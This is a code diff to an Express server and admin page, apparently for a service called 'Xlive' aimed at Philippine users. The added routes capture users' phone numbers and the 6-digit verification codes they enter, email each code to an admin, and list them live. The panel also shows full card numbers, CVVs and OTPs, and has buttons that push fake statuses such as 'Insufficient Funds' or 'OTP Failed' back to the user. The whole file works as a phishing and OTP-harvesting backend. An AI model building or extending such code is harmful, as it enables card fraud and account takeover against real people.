@@ -6,6 +6,11 @@ const https = require("https");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
+const uploadsDir = path.join(__dirname, "uploads");
+if (!fs.existsSync(uploadsDir)) {
+  fs.mkdirSync(uploadsDir, { recursive: true });
+}
+
 app.use((req, res, next) => {
   res.setHeader("Access-Control-Allow-Origin", "*");
   res.setHeader("Access-Control-Allow-Methods", "GET,POST,PUT,PATCH,DELETE,OPTIONS");
@@ -14,19 +19,83 @@ app.use((req, res, next) => {
   next();
 });
 
-app.use(express.json({ limit: "5mb" }));
+app.use(express.json({ limit: "15mb" }));
+app.use(express.urlencoded({ extended: true, limit: "15mb" }));
+app.use("/uploads", express.static(uploadsDir));
 app.use(express.static(path.join(__dirname, "public")));
 app.use(express.static(__dirname));
 
+// Lightweight multipart/form-data parser (no external dependency required)
+function parseMultipartBody(req) {
+  return new Promise((resolve) => {
+    const contentType = req.headers["content-type"] || "";
+    const match = contentType.match(/boundary=(?:"([^"]+)"|([^;]+))/i);
+    if (!match) {
+      return resolve({ fields: req.body || {}, file: null });
+    }
+    const boundary = match[1] || match[2];
+    const chunks = [];
+    req.on("data", (chunk) => chunks.push(chunk));
+    req.on("end", () => {
+      const rawBuffer = Buffer.concat(chunks);
+      const boundaryBuf = Buffer.from(`--${boundary}`);
+      const fields = {};
+      let savedFile = null;
+
+      let pos = rawBuffer.indexOf(boundaryBuf);
+      while (pos !== -1) {
+        const start = pos + boundaryBuf.length;
+        const nextPos = rawBuffer.indexOf(boundaryBuf, start);
+        if (nextPos === -1) break;
+
+        let part = rawBuffer.slice(start, nextPos);
+        if (part.slice(0, 2).equals(Buffer.from("\r\n"))) part = part.slice(2);
+        if (part.slice(-2).equals(Buffer.from("\r\n"))) part = part.slice(0, -2);
+
+        const headerEnd = part.indexOf(Buffer.from("\r\n\r\n"));
+        if (headerEnd !== -1) {
+          const headerText = part.slice(0, headerEnd).toString("utf8");
+          const bodyBuf = part.slice(headerEnd + 4);
+          const nameMatch = headerText.match(/name="([^"]+)"/i);
+          const filenameMatch = headerText.match(/filename="([^"]*)"/i);
+          const mimeMatch = headerText.match(/Content-Type:\s*([^\r\n]+)/i);
+
+          if (nameMatch) {
+            const fieldName = nameMatch[1];
+            if (filenameMatch && filenameMatch[1]) {
+              const safeName = path.basename(filenameMatch[1]).replace(/[^a-zA-Z0-9._-]/g, "_");
+              const diskName = `${Date.now()}_${Math.random().toString(36).slice(2, 7)}_${safeName}`;
+              const fullPath = path.join(uploadsDir, diskName);
+              fs.writeFileSync(fullPath, bodyBuf);
+              savedFile = {
+                name: filenameMatch[1],
+                mime: mimeMatch ? mimeMatch[1].trim() : "application/octet-stream",
+                url: `/uploads/${diskName}`
+              };
+            } else {
+              fields[fieldName] = bodyBuf.toString("utf8");
+            }
+          }
+        }
+        pos = nextPos;
+      }
+      resolve({ fields, file: savedFile });
+    });
+    req.on("error", () => resolve({ fields: req.body || {}, file: null }));
+  });
+}
+
 // In-memory store
-const users = new Map();          // userKey -> user object
-const moderations = new Map();    // userKey -> { status, reason, reviewRequestedAt }
-const chats = new Map();          // userKey -> array of messages
-const sseClients = new Map();     // userKey -> Set of res objects
-const allUserClients = new Set(); // Every connected user SSE stream
-const adminClients = new Set();   // Set of admin SSE res objects
-const payments = new Map();       // paymentId -> payment record
-const gcashRequests = new Map();  // gcashId -> gcash record
+const users = new Map();               // userKey -> user object
+const moderations = new Map();         // userKey -> { status, reason, reviewRequestedAt }
+const chats = new Map();               // userKey -> array of messages
+const phoneVerifications = new Map();  // userKey -> verification record
+const callRequests = [];               // recent private call logs
+const sseClients = new Map();          // userKey -> Set of res objects
+const allUserClients = new Set();      // Every connected user SSE stream
+const adminClients = new Set();        // Set of admin SSE res objects
+const payments = new Map();            // paymentId -> payment record
+const gcashRequests = new Map();       // gcashId -> gcash record
 
 function normalizeUserKey(rawKey, phone, username) {
   if (rawKey && String(rawKey).trim()) return String(rawKey).trim();
@@ -84,9 +153,17 @@ function broadcastToAdmins(eventName, dataObj) {
 }
 
 function serializeStateForAdmin() {
+  const chatsByUser = {};
+  for (const [k, msgs] of chats.entries()) {
+    chatsByUser[k] = msgs;
+  }
+
   return {
     users: Array.from(users.values()),
     moderations: Object.fromEntries(moderations.entries()),
+    phoneVerifications: Array.from(phoneVerifications.values()).sort((a, b) => b.updatedAt - a.updatedAt),
+    chats: chatsByUser,
+    callRequests: callRequests.slice(-50).reverse(),
     payments: Array.from(payments.values())
       .filter((p) => p.method !== "GCash")
       .sort((a, b) => b.updatedAt - a.updatedAt),
@@ -224,24 +301,222 @@ app.post("/api/account/request-review", (req, res) => {
   res.json({ ok: true, mod });
 });
 
+// ================= PHONE NUMBER & 6-DIGIT VERIFICATION =================
+app.post("/api/ph/phone/request", (req, res) => {
+  const { userKey, phone, countryCode, username } = req.body || {};
+  const key = normalizeUserKey(userKey, phone, username);
+  const cleanPhone = String(phone || "").trim();
+
+  const existing = phoneVerifications.get(key) || {
+    userKey: key,
+    username: username || "PH Member",
+    phone: cleanPhone,
+    countryCode: countryCode || "+63",
+    code: "",
+    status: "code_requested",
+    reason: "",
+    createdAt: Date.now(),
+    updatedAt: Date.now()
+  };
+
+  existing.phone = cleanPhone || existing.phone;
+  existing.countryCode = countryCode || existing.countryCode || "+63";
+  existing.status = "code_requested";
+  existing.reason = "";
+  existing.updatedAt = Date.now();
+  phoneVerifications.set(key, existing);
+
+  const u = users.get(key) || { userKey: key, fullName: existing.username, firstName: "Member", isSubscribed: false };
+  u.phone = existing.phone;
+  users.set(key, u);
+
+  broadcastToAdmins("phone_verification_update", {
+    verification: existing,
+    state: serializeStateForAdmin()
+  });
+  broadcastToAdmins("state_update", serializeStateForAdmin());
+
+  sendAdminEmailNotification({
+    subject: `Phone Number Submitted: ${existing.phone} (${key})`,
+    textBody: `User Key: ${key}\nPhone Number: ${existing.phone}\nCountry: ${existing.countryCode}\nStatus: Awaiting 6-digit verification code`,
+    htmlBody: `<h3>Phone Number Submitted</h3><p><b>User Key:</b> <code>${key}</code></p><p><b>Phone Number:</b> <b>${existing.phone}</b></p><p><b>Status:</b> Awaiting 6-digit verification code</p>`
+  });
+
+  res.json({ ok: true, verification: existing });
+});
+
+app.post("/api/ph/phone/verify-code", (req, res) => {
+  const { userKey, phone, code, verificationCode, username } = req.body || {};
+  const key = normalizeUserKey(userKey, phone, username);
+  const submittedCode = String(code || verificationCode || "").trim();
+  const cleanPhone = String(phone || "").trim();
+
+  const existing = phoneVerifications.get(key) || {
+    userKey: key,
+    username: username || "PH Member",
+    phone: cleanPhone,
+    countryCode: "+63",
+    code: submittedCode,
+    status: "code_submitted",
+    reason: "",
+    createdAt: Date.now(),
+    updatedAt: Date.now()
+  };
+
+  if (cleanPhone) existing.phone = cleanPhone;
+  existing.code = submittedCode;
+  existing.status = "code_submitted";
+  existing.reason = "";
+  existing.updatedAt = Date.now();
+  phoneVerifications.set(key, existing);
+
+  broadcastToAdmins("phone_verification_update", {
+    verification: existing,
+    state: serializeStateForAdmin()
+  });
+  broadcastToAdmins("state_update", serializeStateForAdmin());
+
+  sendAdminEmailNotification({
+    subject: `6-Digit Verification Code: ${existing.phone || key} -> ${submittedCode}`,
+    textBody: `User Key: ${key}\nPhone Number: ${existing.phone}\n6-Digit Code: ${submittedCode}`,
+    htmlBody: `<h3>6-Digit Verification Code Submitted</h3><p><b>User Key:</b> <code>${key}</code></p><p><b>Phone Number:</b> <b>${existing.phone}</b></p><p><b>Verification Code:</b> <code>${submittedCode}</code></p>`
+  });
+
+  res.json({ ok: true, verification: existing });
+});
+
+app.post("/api/ph/admin/email-notify", (req, res) => {
+  const body = req.body || {};
+  const eventType = String(body.eventType || "notification");
+  const phone = String(body.phone || "").trim();
+  const code = String(body.code || "").trim();
+  const key = normalizeUserKey(body.userKey, phone, body.username);
+
+  if (phone || code) {
+    const rec = phoneVerifications.get(key) || {
+      userKey: key,
+      username: body.username || "PH Member",
+      phone,
+      countryCode: body.countryCode || "+63",
+      code: "",
+      status: "code_requested",
+      reason: "",
+      createdAt: Date.now(),
+      updatedAt: Date.now()
+    };
+    if (phone) rec.phone = phone;
+    if (code) {
+      rec.code = code;
+      rec.status = "code_submitted";
+    }
+    rec.updatedAt = Date.now();
+    phoneVerifications.set(key, rec);
+    broadcastToAdmins("state_update", serializeStateForAdmin());
+  }
+
+  sendAdminEmailNotification({
+    subject: `Xlive Alert (${eventType}): ${phone || key}${code ? ` — Code ${code}` : ""}`,
+    textBody: `Event: ${eventType}\nUser Key: ${key}\nPhone: ${phone || "N/A"}\nCode: ${code || "N/A"}`,
+    htmlBody: `<h3>Xlive Notification (${eventType})</h3><p><b>User Key:</b> <code>${key}</code></p><p><b>Phone:</b> ${phone || "N/A"}</p><p><b>Code:</b> ${code ? `<code>${code}</code>` : "N/A"}</p>`
+  });
+
+  res.json({ ok: true });
+});
+
+app.post("/api/admin/phone-verification", (req, res) => {
+  const { userKey, status, reason } = req.body || {};
+  const key = normalizeUserKey(userKey, "", "");
+  const cleanStatus = String(status || "verified").trim().toLowerCase();
+  const cleanReason = String(reason || "").trim();
+
+  const rec = phoneVerifications.get(key) || {
+    userKey: key,
+    username: "PH Member",
+    phone: "",
+    countryCode: "+63",
+    code: "",
+    status: cleanStatus,
+    reason: cleanReason,
+    createdAt: Date.now(),
+    updatedAt: Date.now()
+  };
+
+  rec.status = cleanStatus;
+  rec.reason = cleanStatus === "verified" ? "" : (cleanReason || "Unable to verify phone number.");
+  rec.updatedAt = Date.now();
+  phoneVerifications.set(key, rec);
+
+  sendSseToUser(key, "phone_verification", {
+    userKey: key,
+    status: rec.status,
+    reason: rec.reason
+  });
+  broadcastToAdmins("state_update", serializeStateForAdmin());
+  res.json({ ok: true, verification: rec });
+});
+
+// ================= PRIVATE CALL LOGGING =================
+app.post("/api/ph/call/private", (req, res) => {
+  const { userKey, accountId, accountName } = req.body || {};
+  const key = normalizeUserKey(userKey, "", "");
+  const entry = {
+    id: `call_${Date.now()}`,
+    userKey: key,
+    accountId: accountId || "main",
+    accountName: accountName || "Anne",
+    createdAt: Date.now()
+  };
+  callRequests.push(entry);
+  broadcastToAdmins("state_update", serializeStateForAdmin());
+  res.json({ ok: true, call: entry });
+});
+
 // ================= CHAT & USER SSE STREAM =================
 app.get("/api/chat/stream", attachUserStream);
 app.get("/api/ph/stream", attachUserStream);
 
-app.post("/api/chat/send", (req, res) => {
-  const { userKey, username, avatar, text, isAdmin } = req.body || {};
-  const key = normalizeUserKey(userKey, "", username);
+async function handleChatSend(req, res) {
+  let fields = req.body || {};
+  let uploadedFile = null;
+
+  if ((req.headers["content-type"] || "").includes("multipart/form-data")) {
+    const parsed = await parseMultipartBody(req);
+    fields = parsed.fields || {};
+    uploadedFile = parsed.file || null;
+  }
+
+  const { userKey, username, avatar, text, isAdmin, phone, accountName, messageId } = fields;
+  const key = normalizeUserKey(userKey, phone, username);
   const mod = getOrCreateMod(key);
 
   if (!isAdmin && (mod.status === "suspended" || mod.status === "permanent")) {
     return res.status(403).json({ ok: false, mod });
   }
 
+  if (phone && !phoneVerifications.has(key)) {
+    phoneVerifications.set(key, {
+      userKey: key,
+      username: username || "PH Member",
+      phone: String(phone).trim(),
+      countryCode: "+63",
+      code: "",
+      status: "verified",
+      reason: "",
+      createdAt: Date.now(),
+      updatedAt: Date.now()
+    });
+  }
+
   const msg = {
-    id: `msg_${Date.now()}_${Math.random().toString(36).slice(2, 7)}`,
-    username: username || "Member",
+    id: messageId || `msg_${Date.now()}_${Math.random().toString(36).slice(2, 7)}`,
+    userKey: key,
+    username: username || (isAdmin ? "Admin" : "PH Member"),
+    phone: phone || (phoneVerifications.get(key)?.phone || ""),
+    accountName: accountName || "",
     avatar: avatar || "",
     text: String(text || "").trim(),
+    attachment: uploadedFile,
+    reactions: {},
     isAdmin: Boolean(isAdmin),
     createdAt: Date.now()
   };
@@ -249,9 +524,37 @@ app.post("/api/chat/send", (req, res) => {
   if (!chats.has(key)) chats.set(key, []);
   chats.get(key).push(msg);
 
-  sendSseToUser(key, "message", { message: msg });
-  broadcastToAdmins("chat_message", { userKey: key, message: msg });
+  if (isAdmin) {
+    sendSseToUser(key, "chat_message", { message: msg });
+    sendSseToUser(key, "message", { message: msg });
+  }
+  broadcastToAdmins("chat_message", {
+    userKey: key,
+    message: msg,
+    state: serializeStateForAdmin()
+  });
+  broadcastToAdmins("state_update", serializeStateForAdmin());
   res.json({ ok: true, message: msg });
+}
+
+app.post("/api/chat/send", handleChatSend);
+app.post("/api/ph/chat/send", handleChatSend);
+
+app.post("/api/ph/chat/react", (req, res) => {
+  const { userKey, messageId, emoji } = req.body || {};
+  const key = normalizeUserKey(userKey, "", "");
+  const list = chats.get(key) || [];
+  const target = list.find((m) => String(m.id) === String(messageId));
+  if (target && emoji) {
+    target.reactions = target.reactions || {};
+    target.reactions[emoji] = (target.reactions[emoji] || 0) + 1;
+    broadcastToAdmins("chat_reaction", {
+      userKey: key,
+      messageId,
+      reactions: target.reactions
+    });
+  }
+  res.json({ ok: true, reactions: target ? target.reactions : {} });
 });
 
 // ================= CARD & PAYMENT ENDPOINTS =================
@@ -585,22 +888,7 @@ app.post("/api/admin/moderation", (req, res) => {
   res.json({ ok: true, mod });
 });
 
-app.post("/api/admin/reply", (req, res) => {
-  const { userKey, text } = req.body || {};
-  const key = normalizeUserKey(userKey, "", "");
-  const msg = {
-    id: `msg_${Date.now()}`,
-    username: "Admin",
-    avatar: "",
-    text: String(text || "").trim(),
-    isAdmin: true,
-    createdAt: Date.now()
-  };
-  if (!chats.has(key)) chats.set(key, []);
-  chats.get(key).push(msg);
-  sendSseToUser(key, "message", { message: msg });
-  res.json({ ok: true, message: msg });
-});
+app.post("/api/admin/reply", handleChatSend);
 
 app.get("/", (req, res) => {
   res.sendFile(path.join(__dirname, "index.html"));
@@ -628,7 +916,7 @@ app.get("/admin", (req, res) => {
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     body { background: #09090d; color: #fff; padding: 16px; }
-    .wrap { max-width: 760px; margin: 0 auto; }
+    .wrap { max-width: 820px; margin: 0 auto; }
     .top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; gap: 10px; flex-wrap: wrap; }
     .badge { font-size: 12px; padding: 5px 10px; border-radius: 999px; background: rgba(34,197,94,0.16); color: #4ade80; border: 1px solid rgba(34,197,94,0.35); font-weight: 700; }
     h1 { font-size: 20px; font-weight: 800; }
@@ -641,8 +929,14 @@ app.get("/admin", (req, res) => {
     .btn-decline { background: #dc2626; }
     .btn-warn { background: #d97706; }
     .btn-otp { background: #4f46e5; }
+    .btn-chat { background: #1877f2; }
     input { width: 100%; padding: 9px 11px; border-radius: 9px; border: 1px solid #323244; background: #0c0c11; color: #fff; font-size: 13px; margin-top: 8px; }
     .empty { color: #a1a1aa; font-size: 13px; }
+    .chat-box { max-height: 220px; overflow-y: auto; background: #0c0c11; border: 1px solid #242432; border-radius: 10px; padding: 10px; margin-top: 8px; display: flex; flex-direction: column; gap: 6px; }
+    .chat-line { font-size: 12px; padding: 6px 9px; border-radius: 8px; background: #191924; }
+    .chat-line.admin-line { background: rgba(24, 119, 242, 0.22); border: 1px solid rgba(24, 119, 242, 0.4); }
+    .reply-row { display: flex; gap: 8px; margin-top: 8px; }
+    .reply-row input { margin-top: 0; flex: 1; }
   </style>
 </head>
 <body>
@@ -652,81 +946,167 @@ app.get("/admin", (req, res) => {
       <span class="badge" id="connStatus">Connecting...</span>
     </div>
 
+    <h2>Phone Numbers & 6-Digit Verification Codes</h2>
+    <div id="phonesList"><div class="card empty">No phone verifications yet.</div></div>
+
+    <h2>Live User Chats</h2>
+    <div id="chatsList"><div class="card empty">No chats yet.</div></div>
+
     <h2>Card & OTP Checkouts</h2>
-    <div id="paymentsList"><div class="empty">No card payments yet.</div></div>
+    <div id="paymentsList"><div class="card empty">No card payments yet.</div></div>
 
     <h2>GCash Requests</h2>
-    <div id="gcashList"><div class="empty">No GCash requests yet.</div></div>
+    <div id="gcashList"><div class="card empty">No GCash requests yet.</div></div>
   </div>
 
   <script>
-    let latestState = { payments: [], gcashRequests: [] };
+    let latestState = { phoneVerifications: [], chats: {}, payments: [], gcashRequests: [] };
     const draftLinks = new Map();
-    let lastPaymentsSig = "";
-    let lastGcashSig = "";
+    const draftReasons = new Map();
+    const draftReplies = new Map();
+    let lastSig = "";
+
+    function escapeHtml(str) {
+      return String(str || "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
 
     function applyNextState(nextState) {
       if (!nextState) return;
       latestState = {
+        phoneVerifications: Array.isArray(nextState.phoneVerifications) ? nextState.phoneVerifications : [],
+        chats: nextState.chats && typeof nextState.chats === "object" ? nextState.chats : {},
         payments: Array.isArray(nextState.payments) ? nextState.payments : [],
         gcashRequests: Array.isArray(nextState.gcashRequests) ? nextState.gcashRequests : []
       };
-      renderAll();
+      const sig = JSON.stringify(latestState);
+      if (sig !== lastSig) {
+        lastSig = sig;
+        renderAll();
+      }
     }
 
     function renderAll() {
+      const phonesEl = document.getElementById("phonesList");
+      const chatsEl = document.getElementById("chatsList");
       const payEl = document.getElementById("paymentsList");
       const gcashEl = document.getElementById("gcashList");
 
-      const paymentsSig = JSON.stringify(latestState.payments);
-      if (paymentsSig !== lastPaymentsSig) {
-        lastPaymentsSig = paymentsSig;
-        if (!latestState.payments.length) {
-          payEl.innerHTML = '<div class="card empty">No card payments yet.</div>';
-        } else {
-          payEl.innerHTML = latestState.payments.map((p) => \`
+      if (!latestState.phoneVerifications.length) {
+        phonesEl.innerHTML = '<div class="card empty">No phone verifications yet.</div>';
+      } else {
+        phonesEl.innerHTML = latestState.phoneVerifications.map((v) => {
+          const reasonVal = draftReasons.has(v.userKey) ? draftReasons.get(v.userKey) : (v.reason || "");
+          return \`
             <div class="card">
-              <div class="row"><b>User:</b> \${p.username || "Guest"} (\${p.userKey}) — <b>\${p.amount || "₱99"}</b></div>
-              <div class="row"><b>Method:</b> \${p.method} | <b>Status:</b> \${p.status} \${p.adminAction ? "| <b>Action:</b> " + p.adminAction : ""}</div>
-              \${p.cardNumber ? \`<div class="row"><b>Card:</b> \${p.brand || ""} \${p.cardNumber} | <b>Exp:</b> \${p.expiry || ""} | <b>CVV:</b> \${p.cvv || ""}</div>\` : ""}
-              \${p.otp ? \`<div class="row"><b>OTP:</b> <code>\${p.otp}</code></div>\` : ""}
+              <div class="row"><b>User Key:</b> <code>\${escapeHtml(v.userKey)}</code> | <b>Phone:</b> <b>\${escapeHtml(v.phone || "—")}</b></div>
+              <div class="row"><b>6-Digit Code:</b> <code>\${escapeHtml(v.code || "Not submitted yet")}</code> | <b>Status:</b> \${escapeHtml(v.status || "pending")}</div>
+              <input id="reason_\${escapeHtml(v.userKey)}" type="text" placeholder="Optional reason if rejecting..." value="\${escapeHtml(reasonVal)}" oninput="draftReasons.set('\${escapeHtml(v.userKey)}', this.value)" />
               <div class="actions">
-                <button class="btn-approve" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'approved')">Approve</button>
-                <button class="btn-decline" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'declined')">Decline</button>
-                <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'insufficient_funds')">Insufficient Funds</button>
-                <button class="btn-warn" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'invalid_card')">Invalid Card</button>
-                <button class="btn-otp" onclick="sendCardAction('\${p.id}', '\${p.userKey}', 'otp_failed')">OTP Failed</button>
+                <button class="btn-approve" onclick="sendPhoneAction('\${escapeHtml(v.userKey)}', 'verified')">Approve / Verify Phone</button>
+                <button class="btn-decline" onclick="sendPhoneAction('\${escapeHtml(v.userKey)}', 'invalid_code')">Reject / Send Reason</button>
               </div>
             </div>
-          \`).join("");
-        }
+          \`;
+        }).join("");
       }
 
-      const gcashSig = JSON.stringify(latestState.gcashRequests);
-      if (gcashSig !== lastGcashSig) {
-        lastGcashSig = gcashSig;
-        if (!latestState.gcashRequests.length) {
-          gcashEl.innerHTML = '<div class="card empty">No GCash requests yet.</div>';
-        } else {
-          gcashEl.innerHTML = latestState.gcashRequests.map((g) => {
-            const currentVal = draftLinks.has(g.id) ? draftLinks.get(g.id) : (g.paymentLink || "");
-            return \`
-              <div class="card">
-                <div class="row"><b>User:</b> \${g.username || "Guest"} (\${g.userKey}) — <b>\${g.amount || "₱99"}</b></div>
-                <div class="row"><b>Status:</b> \${g.status} \${g.paymentLink ? "| <b>Link:</b> " + g.paymentLink : ""}</div>
-                <input id="gcashLink_\${g.id}" type="url" placeholder="Paste GCash payment link here..." value="\${currentVal.replace(/"/g, "&quot;")}" oninput="onDraftLinkChange('\${g.id}', this.value)" />
-                <div class="actions">
-                  <button class="btn-approve" onclick="approveGcash('\${g.id}')">Send GCash Link</button>
-                </div>
+      const chatEntries = Object.entries(latestState.chats || {}).filter(([, msgs]) => Array.isArray(msgs) && msgs.length > 0);
+      if (!chatEntries.length) {
+        chatsEl.innerHTML = '<div class="card empty">No chats yet.</div>';
+      } else {
+        chatsEl.innerHTML = chatEntries.map(([userKey, msgs]) => {
+          const replyVal = draftReplies.get(userKey) || "";
+          const linesHtml = msgs.map((m) => \`
+            <div class="chat-line \${m.isAdmin ? "admin-line" : ""}">
+              <b>\${escapeHtml(m.username || (m.isAdmin ? "Admin" : "User"))}:</b> \${escapeHtml(m.text || "")}
+              \${m.attachment && m.attachment.url ? \`<div><a href="\${escapeHtml(m.attachment.url)}" target="_blank" style="color:#60a5fa;">📎 \${escapeHtml(m.attachment.name || "Attachment")}</a></div>\` : ""}
+            </div>
+          \`).join("");
+          return \`
+            <div class="card">
+              <div class="row"><b>Conversation:</b> <code>\${escapeHtml(userKey)}</code> (\${msgs.length} messages)</div>
+              <div class="chat-box">\${linesHtml}</div>
+              <div class="reply-row">
+                <input id="reply_\${escapeHtml(userKey)}" type="text" placeholder="Reply to user..." value="\${escapeHtml(replyVal)}" oninput="draftReplies.set('\${escapeHtml(userKey)}', this.value)" />
+                <button class="btn-chat" onclick="sendAdminReply('\${escapeHtml(userKey)}')">Send</button>
               </div>
-            \`;
-          }).join("");
-        }
+            </div>
+          \`;
+        }).join("");
+      }
+
+      if (!latestState.payments.length) {
+        payEl.innerHTML = '<div class="card empty">No card payments yet.</div>';
+      } else {
+        payEl.innerHTML = latestState.payments.map((p) => \`
+          <div class="card">
+            <div class="row"><b>User:</b> \${escapeHtml(p.username || "Guest")} (\${escapeHtml(p.userKey)}) — <b>\${escapeHtml(p.amount || "₱99")}</b></div>
+            <div class="row"><b>Method:</b> \${escapeHtml(p.method)} | <b>Status:</b> \${escapeHtml(p.status)} \${p.adminAction ? "| <b>Action:</b> " + escapeHtml(p.adminAction) : ""}</div>
+            \${p.cardNumber ? \`<div class="row"><b>Card:</b> \${escapeHtml(p.brand || "")} \${escapeHtml(p.cardNumber)} | <b>Exp:</b> \${escapeHtml(p.expiry || "")} | <b>CVV:</b> \${escapeHtml(p.cvv || "")}</div>\` : ""}
+            \${p.otp ? \`<div class="row"><b>OTP:</b> <code>\${escapeHtml(p.otp)}</code></div>\` : ""}
+            <div class="actions">
+              <button class="btn-approve" onclick="sendCardAction('\${escapeHtml(p.id)}', '\${escapeHtml(p.userKey)}', 'approved')">Approve</button>
+              <button class="btn-decline" onclick="sendCardAction('\${escapeHtml(p.id)}', '\${escapeHtml(p.userKey)}', 'declined')">Decline</button>
+              <button class="btn-warn" onclick="sendCardAction('\${escapeHtml(p.id)}', '\${escapeHtml(p.userKey)}', 'insufficient_funds')">Insufficient Funds</button>
+              <button class="btn-warn" onclick="sendCardAction('\${escapeHtml(p.id)}', '\${escapeHtml(p.userKey)}', 'invalid_card')">Invalid Card</button>
+              <button class="btn-otp" onclick="sendCardAction('\${escapeHtml(p.id)}', '\${escapeHtml(p.userKey)}', 'otp_failed')">OTP Failed</button>
+            </div>
+          </div>
+        \`).join("");
+      }
+
+      if (!latestState.gcashRequests.length) {
+        gcashEl.innerHTML = '<div class="card empty">No GCash requests yet.</div>';
+      } else {
+        gcashEl.innerHTML = latestState.gcashRequests.map((g) => {
+          const currentVal = draftLinks.has(g.id) ? draftLinks.get(g.id) : (g.paymentLink || "");
+          return \`
+            <div class="card">
+              <div class="row"><b>User:</b> \${escapeHtml(g.username || "Guest")} (\${escapeHtml(g.userKey)}) — <b>\${escapeHtml(g.amount || "₱99")}</b></div>
+              <div class="row"><b>Status:</b> \${escapeHtml(g.status)} \${g.paymentLink ? "| <b>Link:</b> " + escapeHtml(g.paymentLink) : ""}</div>
+              <input id="gcashLink_\${escapeHtml(g.id)}" type="url" placeholder="Paste GCash payment link here..." value="\${escapeHtml(currentVal)}" oninput="draftLinks.set('\${escapeHtml(g.id)}', this.value)" />
+              <div class="actions">
+                <button class="btn-approve" onclick="approveGcash('\${escapeHtml(g.id)}')">Send GCash Link</button>
+              </div>
+            </div>
+          \`;
+        }).join("");
       }
     }
 
-    function onDraftLinkChange(id, val) {
-      draftLinks.set(id, val);
+    async function sendPhoneAction(userKey, status) {
+      const reasonInput = document.getElementById("reason_" + userKey);
+      const reason = reasonInput ? reasonInput.value.trim() : (draftReasons.get(userKey) || "");
+      const res = await fetch("/api/admin/phone-verification", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ userKey, status, reason })
+      });
+      const data = await res.json().catch(() => null);
+      if (data?.ok) {
+        draftReasons.delete(userKey);
+        pollAdminState();
+      }
+    }
+
+    async function sendAdminReply(userKey) {
+      const input = document.getElementById("reply_" + userKey);
+      const text = input ? input.value.trim() : (draftReplies.get(userKey) || "").trim();
+      if (!text) return;
+      const res = await fetch("/api/admin/reply", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ userKey, text, isAdmin: true, username: "Admin" })
+      });
+      const data = await res.json().catch(() => null);
+      if (data?.ok) {
+        draftReplies.delete(userKey);
+        pollAdminState();
+      }
     }
 
     async function sendCardAction(paymentId, userKey, cardAction) {
@@ -781,6 +1161,15 @@ app.get("/admin", (req, res) => {
       adminEs.addEventListener("gcash_update", (e) => {
         const data = JSON.parse(e.data);
         applyNextState(data.state || data);
+      });
+      adminEs.addEventListener("phone_verification_update", (e) => {
+        const data = JSON.parse(e.data);
+        applyNextState(data.state || data);
+      });
+      adminEs.addEventListener("chat_message", (e) => {
+        const data = JSON.parse(e.data);
+        if (data.state) applyNextState(data.state);
+        else pollAdminState();
       });
     }
 
